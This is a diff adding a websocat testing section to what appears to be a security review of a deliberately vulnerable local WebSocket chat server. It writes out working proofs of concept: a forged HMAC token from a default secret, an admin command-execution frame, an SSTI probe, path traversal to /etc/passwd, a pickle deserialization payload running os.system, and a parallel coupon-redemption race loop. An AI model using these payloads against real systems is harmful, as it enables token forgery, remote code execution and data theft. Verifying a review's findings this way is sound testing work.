@@ -2,6 +2,73 @@
 
 Snippet: [ws_chat_03.py](ws_chat_03.py)
 
+## Testing with websocat
+
+Install: `winget install websocat`. Run the server with `python ws_chat_03.py` (needs `pip install "websockets<14" jinja2`, and a `logs/` folder with at least one `.log` file for the `export` test).
+
+**Connect with a forged token** (works because `WS_SECRET` defaults to `"dev-secret"`, finding 4):
+
+```powershell
+python -c "import hmac,hashlib; print('alice.' + hmac.new(b'dev-secret', b'alice', hashlib.sha256).hexdigest())"
+```
+
+```powershell
+websocat "ws://localhost:8765/ws?token=alice.<paste-the-hash>"
+```
+
+**Connect with a cookie instead** (tests the `authenticate()` cookie path against the hardcoded `SESSIONS` entry):
+
+```powershell
+websocat -H="Cookie: sid=a1b2c3" ws://localhost:8765/ws
+```
+
+Once connected, type one JSON frame per line:
+
+Admin RCE (finding 1, `role` taken from the message body):
+```
+{"op":"admin","role":"admin","cmd":"whoami"}
+```
+
+SSTI probe (finding 3):
+```
+{"op":"banner","room":"{{7*7}}"}
+```
+
+Path traversal (finding 7 — remember the forced `.log` suffix, so the path must still end `.log`):
+```
+{"op":"export","room":"../../etc/passwd"}
+```
+
+Pickle RCE (finding 2) — build the payload first:
+```powershell
+python -c "
+import pickle, base64, os
+class P:
+    def __reduce__(self):
+        return (os.system, ('whoami',))
+print(base64.b64encode(pickle.dumps(P())).decode())
+"
+```
+then send:
+```
+{"op":"restore","state":"<paste-the-base64>"}
+```
+
+**One-shot, non-interactive** (send one line and print the reply):
+
+```powershell
+echo '{"op":"redeem","code":"WELCOME10"}' | websocat -n1 "ws://localhost:8765/ws?token=alice.<hash>"
+```
+
+**Redeem race (finding 9)** needs several concurrent connections — one-shot calls in parallel:
+
+```powershell
+for ($i=0; $i -lt 20; $i++) {
+    Start-Job { echo '{"op":"redeem","code":"WELCOME10"}' | websocat -n1 "ws://localhost:8765/ws?token=alice.<hash>" }
+}
+Get-Job | Wait-Job | Receive-Job
+```
+
 ## Findings, ordered by priority
 
 | # | Location | Vulnerability | CWE | Auth needed | Severity |
